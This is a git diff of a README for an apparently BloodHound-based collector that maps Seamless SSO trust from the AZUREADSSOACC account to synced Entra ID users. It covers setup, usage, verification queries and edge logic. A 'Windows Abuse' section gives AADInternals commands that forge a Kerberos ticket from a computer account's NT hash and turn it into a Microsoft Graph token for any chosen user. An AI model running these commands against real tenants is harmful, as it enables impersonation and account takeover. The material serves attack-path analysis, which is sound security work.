@@ -6,7 +6,47 @@ From an administrative perspective, Seamless SSO is lightweight to deploy and do
 
 It works by creating a new service account (AZUREADSSOACC) in Active Directory that represents the secure token service in Entra ID. If there are multiple AD forests, each computer account will have its own unique Kerberos decryption key. The password for the service account is synced to Entra ID, and the user will exchange a service ticket for a DesktopSingleSignOn cookie that can be used to obtain an access token for the user.
 
+# Nodes and Edges
+
+![alt text](image.png)
+
+## DesktopSSOIDentityTransform Edge
+
+| Property        | Value      |
+| --------------- | ---------- |
+| Start node type | [Computer] |
+| End node type   | [AZUser]   |
+| Transitive      | Yes        |
+
+### Creation Logic
+
+There are four requirements for SSSO edges to exist:
+
+1. The source node must have a servicePrincipalName of
+
+```
+        HTTP/autologon.microsoftazuread-sso.com
+```
+
+2. The source node must be enabled
+
+3. The AZTenant properties are the following:
+
+   (Enable: True) AND
+
+   (Exists: True) AND
+
+   Domains: At least one domain
+
+4. The destination node must have an onPremisesSid property set. This can be inferred with the existence of a “SyncedToADUser” edge, or we can collect and set the property.
+
+### !!! Important Note !!!
+
+The logic for the DesktopSSOIdentityTransform edge implies that a compromised AZUREADSSOACC can compromise ANY synced user. This is correct as it doesn't matter which domain the synced user belongs to.
+
 # Usage
+
+## Setup
 
 Create a new virtual environment
 
@@ -33,7 +73,6 @@ Generate an API key for a BH user and save the values in the appropriate variabl
 BH_URL = "PATH TO YOUR BH INSTANCE"
 TOKEN_ID = "ID OF TOKEN FROM THE PREVIOUS STEP"
 TOKEN_KEY = "KEY FROM PREVIOUS STEP"
-
 ```
 
 You need to obtain a token for the registration endpoint which can be done with the following command:
@@ -50,19 +89,21 @@ MSAPPPROXY_TOKEN = "eyJY0...."
 
 Set the output file to the desired filename.
 
-Option A: Run the collector with automaic upload
+## Option A: Run the collector with automatic upload
 
 ```
 ./collect.py --upload
 ```
 
-Option B: Run the colletor and manually upload the file:
+## Option B: Run the colletor and manually upload the file:
 
 ```
 ./collect.py
 ```
 
 Once finished, upload the resulting JSON in the BHE admin panel
+
+## Verify
 
 To verify the collector worked, run the following query in the Cypher query panel in BloodHound:
 
@@ -79,6 +120,14 @@ RETURN p
 MATCH p=(c:Computer) - [:DesktopSSOIdentityTransform] -> (:AZUser) - [:SyncedToADUser] -> (a:User)
 WHERE c.domain <> a.domain
 RETURN p
+```
+
+# Windows Abuse
+
+```
+Import-Module AADInternals
+$ticket = New-AADIntKerberosTicket -SidString <SID OF TARGET USER> -Hash <NT HASH OF COMPUTER ACCOUNT>
+$accessToken = Get-AADIntAccessTokenForMSGraph -KerberosTicket $ticket -Domain <DOMAIN OF COMPUTER ACCOUNT>
 ```
 
 # References
